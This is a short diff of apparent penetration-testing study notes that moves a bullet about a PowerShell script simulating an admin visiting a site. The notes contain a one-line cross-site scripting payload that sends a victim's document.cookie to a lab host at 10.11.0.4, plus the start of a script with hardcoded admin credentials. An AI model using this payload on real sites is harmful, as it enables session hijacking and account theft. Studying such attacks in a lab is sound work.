@@ -3,11 +3,9 @@
 - Script redirect attacker
 - New image setup
 - Img src
-
+- Powershell admin simulate visit site script
 
 `<script>new Image().src="http://10.11.0.4/cool.jpg?output="+document.cookie;</script>`
-
-- Powershell admin simulate visit site script
 
 `$username="admin" `\
 `$password="p@ssw0rd"`\
